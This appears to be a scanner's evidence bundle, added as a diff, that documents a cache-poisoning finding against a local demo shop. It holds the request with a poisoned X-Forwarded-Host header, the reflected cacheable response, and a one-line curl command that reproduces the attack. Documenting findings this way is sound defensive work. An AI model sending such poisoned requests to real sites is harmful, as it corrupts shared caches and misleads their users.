@@ -1,0 +1,24 @@
+# AegisOps evidence bundle
+# Finding: Unkeyed X-Forwarded-Host reflected in cacheable response (cache poisoning)
+# Severity: high · Check: cache-key
+# Bundle sha256: df4fc788a97307406610975c432b9a325b57455d86da782d5f0e0a6738882b62
+
+GET http://127.0.0.1:8765/ HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+X-Forwarded-Host: aegisops-poison.example
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 20:52:04 GMT
+Content-Type: text/html
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+<h1>Demo Shop</h1><link rel='canonical' href='https://aegisops-poison.example/'><p>Welcome.</p><script src='/static/app.js'></script>
+
+--- reproducible curl ---
+curl -i http://127.0.0.1:8765/ -H 'X-Forwarded-Host: aegisops-poison.example'
+
